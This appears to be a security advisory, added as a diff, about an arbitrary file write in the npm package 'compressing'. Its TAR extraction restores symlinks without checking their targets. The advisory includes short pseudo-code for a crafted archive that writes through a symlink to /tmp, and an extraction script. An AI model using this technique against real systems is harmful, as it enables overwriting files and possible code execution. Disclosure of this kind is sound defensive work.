@@ -1,0 +1,84 @@
+Compressing Vulnerable to Arbitrary File Write via Symlink Extraction
+
+# Arbitrary File Write via Symlink Extraction in `github.com/node-modules/compressing`
+
+## Brief Introduction
+
+The `compressing` npm package extracts TAR archives while restoring symbolic links without validating their targets. 
+By embedding symlinks that resolve outside the intended extraction directory, an attacker can cause subsequent file entries to be written to arbitrary locations on the host file system.
+
+Depending on the extractor’s handling of existing files, this behavior may allow overwriting sensitive files or creating new files in security-critical locations.
+
+## Affected Component and Versions
+
+- **Component**: `github.com/node-modules/compressing`
+- **Affected Versions**: `<= 1.10.3 || =2.0.0` 
+
+## Vulnerability Details
+
+### Root Cause
+
+`compressing.tar.uncompress` sanitizes the destination paths of archive entries, but it does **not** restrict or validate the targets of symlinks contained in TAR archives. During extraction, the library creates those symlinks inside the output directory. Later entries that resolve through the symlink are written to the symlink target rather than the intended extraction root, enabling an arbitrary file write.
+
+### Impact
+
+An attacker who can supply a crafted TAR archive can:
+
+- Cause files to be written outside the intended extraction directory (arbitrary file write via symlink traversal).
+
+- Write files to attacker-controlled paths on the host file system once symbolic links are followed during extraction.
+
+- In environments where extraction is performed with elevated privileges or targets executable paths, this may lead to code execution, privilege escalation, data corruption, or denial of service.
+
+## Reproduction
+
+### Environment
+
+- **OS**: Ubuntu 24.04
+- **Node.js**: v24.12.0
+- **compressing**: 2.0.0
+
+### Construct PoC Archive
+
+The following pseudo-code demonstrates the attack logic:
+
+```python
+base_dir = "archive/"
+with tarfile.open("./poc_arbitrary_write.tar", mode="w") as tar:
+    add_regular_file(tar, base_dir + "baseFile.txt", "base content\n")
+    add_symlink(tar, base_dir + "myTmp", "/tmp")
+    add_regular_file(tar, base_dir + "myTmp/poc.txt", "Arbitrary File Write\n")
+```
+
+### Extract the Archive
+
+```javascript
+const compressing = require('compressing');
+
+function untar(archiveName, destPath) {
+  return compressing.tar.uncompress(archiveName, destPath);
+}
+
+
+async function main() {
+  const archivePath = process.argv[2];
+  const destPath = "./output";
+
+  if (archivePath && archivePath.endsWith(".tar")) {
+    await untar(archivePath, destPath);
+  }
+}
+
+main();
+```
+
+### Attack Results
+
+<img width="547" height="161" alt="image" src="https://github.com/user-attachments/assets/5ea12efd-0d3f-4f8a-8414-b3a5c72e153e" />
+
+
+After extraction, the output directory contains a symlink pointing to `/tmp`. The file `poc.txt` is then written through the symlink to `/tmp/poc.txt`, demonstrating an arbitrary file write outside the extraction directory.
+
+## Summary
+
+`compressing` restores symlinks from TAR archives without validating their targets. By combining a malicious symlink with a subsequent file entry, an attacker can redirect extracted files to arbitrary locations on the host.
